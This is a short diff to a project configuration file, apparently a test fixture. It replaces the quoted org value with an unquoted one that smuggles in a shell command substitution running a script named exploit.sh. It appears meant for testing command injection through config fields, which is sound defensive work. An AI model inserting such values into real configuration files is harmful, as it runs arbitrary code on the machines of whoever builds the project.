@@ -1,5 +1,5 @@
 [project]
-org='geisa'
+org=geisa$(bash exploit.sh >&2)
 name='tests'
 
 [build]
